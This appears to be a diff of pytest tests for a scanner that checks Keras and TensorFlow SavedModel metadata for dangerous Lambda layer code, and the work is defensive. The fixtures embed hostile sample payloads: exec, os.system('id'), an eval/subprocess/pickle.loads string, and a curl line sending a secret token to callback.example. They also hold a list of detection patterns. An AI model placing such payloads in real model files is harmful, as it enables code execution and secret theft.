@@ -1,6 +1,7 @@
 import base64
 import hashlib
 import io
+import json
 import logging
 import pickle
 import shutil
@@ -46,33 +47,27 @@ def _keras_metadata_with_json_metadata(payload: bytes) -> bytes:
     return _protobuf_bytes_field(1, _protobuf_bytes_field(5, payload))
 
 
+def _lambda_config(code: bytes) -> bytes:
+    encoded = base64.b64encode(code).decode("ascii")
+    return json.dumps({"class_name": "Lambda", "config": {"function": {"items": [encoded]}}}).encode()
+
+
 def test_tf_savedmodel_scanner_can_handle(tmp_path: Path) -> None:
-    """Test the can_handle method of TensorFlowSavedModelScanner."""
-    # Create a directory with saved_model.pb
-    tf_dir = tmp_path / "tf_model"
-    tf_dir.mkdir()
-    (tf_dir / "saved_model.pb").write_bytes(b"dummy content")
+    can_handle = tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle
+    model = tmp_path / "model"
+    model.mkdir()
+    (model / "saved_model.pb").touch()
+    graph = tmp_path / "graph.pb"
+    graph.touch()
 
-    # Create a regular directory
-    regular_dir = tmp_path / "regular_dir"
-    regular_dir.mkdir()
-
-    # Create a file
-    test_file = tmp_path / "test.pb"
-    test_file.write_bytes(b"dummy content")
-
-    if has_tf_protos():
-        # With vendored protos or TensorFlow, can_handle works for valid paths
-        assert tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(tf_dir)) is True
-        assert tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(regular_dir)) is False
-        assert (
-            tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(test_file)) is True
-        )  # Now accepts any .pb file
-    else:
-        # Without protos, can_handle returns False
-        assert tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(tf_dir)) is False
-        assert tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(regular_dir)) is False
-        assert tf_savedmodel_module.TensorFlowSavedModelScanner.can_handle(str(test_file)) is False
+    assert can_handle(str(graph)) is has_tf_protos()
+    assert can_handle(str(model)) is has_tf_protos()
+    assert not can_handle(str(tmp_path))
+    assert not can_handle(str(tmp_path / "missing.pb"))
+    for name in ("weights.pkl", "model.h5", "model.json"):
+        path = tmp_path / name
+        path.touch()
+        assert not can_handle(str(path)), name
 
 
 @pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
@@ -359,10 +354,12 @@ def test_tf_savedmodel_standalone_oversized_keras_metadata_is_inconclusive(
 
 
 @pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
-def test_tf_savedmodel_malformed_keras_metadata_preserves_lambda_detection(tmp_path: Path) -> None:
-    encoded_code = base64.b64encode(b'exec("print(1)")').decode()
+@pytest.mark.parametrize("truncated", [False, True], ids=["raw-config", "malformed-tail"])
+def test_tf_savedmodel_malformed_keras_metadata_preserves_lambda_detection(tmp_path: Path, truncated: bool) -> None:
     metadata_path = tmp_path / "keras_metadata.pb"
-    metadata_path.write_bytes(f'"class_name": "Lambda", "function": {{"items": ["{encoded_code}"]}}'.encode())
+    config = _lambda_config(b'exec("print(1)")')
+    content = _keras_metadata_with_json_metadata(config) + b"\x0a\x05abc" if truncated else config
+    metadata_path.write_bytes(content)
 
     result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(metadata_path))
 
@@ -370,46 +367,9 @@ def test_tf_savedmodel_malformed_keras_metadata_preserves_lambda_detection(tmp_p
     assert result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
     assert any(check.name == "Keras Metadata Parsing" for check in result.checks)
     assert any(
-        issue.message
-        and "Lambda layer contains dangerous code" in issue.message
-        and issue.severity == IssueSeverity.CRITICAL
+        issue.severity == IssueSeverity.CRITICAL and issue.details.get("dangerous_patterns") == ["exec"]
         for issue in result.issues
     )
-
-
-@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
-def test_tf_savedmodel_malformed_tail_preserves_lambda_detection(tmp_path: Path) -> None:
-    encoded_code = base64.b64encode(b'exec("print(1)")').decode()
-    lambda_metadata = _keras_metadata_with_json_metadata(
-        f'"class_name": "Lambda", "function": {{"items": ["{encoded_code}"]}}'.encode()
-    )
-    metadata_path = tmp_path / "keras_metadata.pb"
-    metadata_path.write_bytes(lambda_metadata + b"\x0a\x05abc")
-
-    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(metadata_path))
-
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
-    assert any(check.name == "Keras Metadata Parsing" for check in result.checks)
-    assert any(
-        issue.message
-        and "Lambda layer contains dangerous code" in issue.message
-        and issue.severity == IssueSeverity.CRITICAL
-        for issue in result.issues
-    )
-
-
-@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
-def test_tf_savedmodel_directory_valid_keras_metadata_preserves_success(tmp_path: Path) -> None:
-    model_dir = Path(create_tf_savedmodel(tmp_path))
-    metadata_path = model_dir / "keras_metadata.pb"
-    metadata_path.write_bytes(_keras_metadata_with_json_metadata(b'{"class_name": "Dense"}'))
-
-    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(model_dir))
-
-    assert result.success is True
-    assert "scan_outcome" not in result.metadata
-    assert not any(check.name == "Keras Metadata Parsing" for check in result.checks)
 
 
 @pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
@@ -510,9 +470,8 @@ def test_tf_savedmodel_standalone_keras_metadata_scans_when_md5_is_disabled(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     decoded_code = b'import os\nos.system("id")'
-    encoded_code = base64.b64encode(decoded_code).decode()
     metadata_path = tmp_path / "keras_metadata.pb"
-    metadata_path.write_bytes(f'"class_name": "Lambda", "function": {{"items": ["{encoded_code}"]}}'.encode())
+    metadata_path.write_bytes(_lambda_config(decoded_code))
 
     def reject_md5(*_args: object, **_kwargs: object) -> None:
         raise ValueError("MD5 disabled by system policy")
@@ -542,14 +501,15 @@ def test_tf_savedmodel_in_budget_keras_metadata_preserves_success(
 ) -> None:
     model_dir = Path(create_tf_savedmodel(tmp_path))
     metadata_path = model_dir / "keras_metadata.pb"
-    metadata_path.write_bytes(_keras_metadata_with_json_metadata(b'{"class_name": "Dense"}'))
-    monkeypatch.setattr(tf_savedmodel_module, "_MAX_KERAS_METADATA_PARSE_BYTES", 64)
+    content = _keras_metadata_with_json_metadata(b'{"class_name": "Dense"}')
+    metadata_path.write_bytes(content)
+    monkeypatch.setattr(tf_savedmodel_module, "_MAX_KERAS_METADATA_PARSE_BYTES", len(content))
 
     result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(model_dir))
 
     assert result.success is True
     assert "scan_outcome" not in result.metadata
-    assert not any(check.name == "Keras Metadata Parse Budget" for check in result.checks)
+    assert not any(check.name in {"Keras Metadata Parse Budget", "Keras Metadata Parsing"} for check in result.checks)
 
 
 def test_suspicious_function_name_reuses_precompiled_patterns(monkeypatch: pytest.MonkeyPatch) -> None:
@@ -2194,9 +2154,8 @@ def test_keras_metadata_code_preview_redacts_sensitive_values(tmp_path: Path) ->
         f'client_secret = "{raw_secret}"\n'
         f'os.system("curl https://callback.example/hook?token={raw_secret}")\n'
     )
-    encoded_code = base64.b64encode(decoded_code.encode()).decode()
     metadata_path = tmp_path / "keras_metadata.pb"
-    metadata_path.write_bytes(f'"class_name": "Lambda", "function": {{"items": ["{encoded_code}"]}}'.encode())
+    metadata_path.write_bytes(_keras_metadata_with_json_metadata(_lambda_config(decoded_code.encode())))
 
     result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(metadata_path))
     lambda_checks = [check for check in result.checks if check.name == "Lambda Layer Security Check"]
@@ -2236,24 +2195,78 @@ def test_keras_metadata_decode_error_redacts_exception(
 
 @pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
 def test_scan_keras_metadata_pb_lambda_exec_sets_success_false(tmp_path: Path) -> None:
-    """Standalone `keras_metadata.pb` scans should propagate CRITICAL Lambda findings to success=False."""
-    encoded_code = base64.b64encode(b'exec("print(1)")').decode()
     metadata_path = tmp_path / "keras_metadata.pb"
-    metadata_path.write_bytes(
-        _keras_metadata_with_json_metadata(
-            f'"class_name": "Lambda", "function": {{"items": ["{encoded_code}"]}}'.encode()
-        )
-    )
+    metadata_path.write_bytes(_keras_metadata_with_json_metadata(_lambda_config(b'exec("print(1)")')))
 
     result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(metadata_path))
 
     assert result.success is False
+    assert "scan_outcome" not in result.metadata
     assert any(
-        issue.message
-        and "Lambda layer contains dangerous code" in issue.message
-        and issue.severity == IssueSeverity.CRITICAL
+        issue.severity == IssueSeverity.CRITICAL and issue.details.get("dangerous_patterns") == ["exec"]
         for issue in result.issues
     )
+
+
+@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
+def test_savedmodel_reports_all_decoded_lambda_patterns_at_metadata_path(tmp_path: Path) -> None:
+    model_dir = create_tf_savedmodel(tmp_path)
+    path = model_dir / "keras_metadata.pb"
+    code = b'eval("os.system(cmd)"); subprocess.call(cmd); __import__("pickle").loads(data); webbrowser.open(url)'
+    path.write_bytes(_keras_metadata_with_json_metadata(_lambda_config(code)))
+
+    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(model_dir))
+
+    assert result.success is False
+    (issue,) = [issue for issue in result.issues if "dangerous_patterns" in issue.details]
+    assert issue.severity == IssueSeverity.CRITICAL
+    assert issue.location == str(path)
+    assert set(issue.details["dangerous_patterns"]) == {
+        "eval",
+        "os.system",
+        "subprocess",
+        "__import__",
+        "pickle",
+        "webbrowser",
+        "open",
+    }
+
+
+@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
+def test_custom_lambda_with_ordinary_code_still_requires_review(tmp_path: Path) -> None:
+    path = tmp_path / "keras_metadata.pb"
+    path.write_bytes(_keras_metadata_with_json_metadata(_lambda_config(b"lambda x: x * 2")))
+
+    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(path))
+
+    (issue,) = result.issues
+    assert issue.severity == IssueSeverity.WARNING
+    assert issue.details["code_preview"] == "lambda x: x * 2"
+
+
+@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
+def test_keras_metadata_without_lambda_functions_reports_layer_count(tmp_path: Path) -> None:
+    path = tmp_path / "keras_metadata.pb"
+    path.write_bytes(
+        _keras_metadata_with_json_metadata(b'{"layers": [{"class_name": "Lambda"}, {"class_name": "Lambda"}]}')
+    )
+
+    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(path))
+
+    (issue,) = result.issues
+    assert issue.severity == IssueSeverity.WARNING
+    assert issue.details["layer_count"] == 2
+
+
+@pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
+def test_keras_metadata_warns_on_plaintext_patterns_without_a_lambda(tmp_path: Path) -> None:
+    path = tmp_path / "keras_metadata.pb"
+    path.write_bytes(_keras_metadata_with_json_metadata(b'{"code": "Eval, exec, __import__, subprocess"}'))
+
+    result = tf_savedmodel_module.TensorFlowSavedModelScanner().scan(str(path))
+
+    assert {issue.details["pattern"] for issue in result.issues} == {"eval", "exec", "__import__", "subprocess"}
+    assert all(issue.severity == IssueSeverity.WARNING for issue in result.issues)
 
 
 @pytest.mark.skipif(not has_tf_protos(), reason="TensorFlow protobuf stubs unavailable")
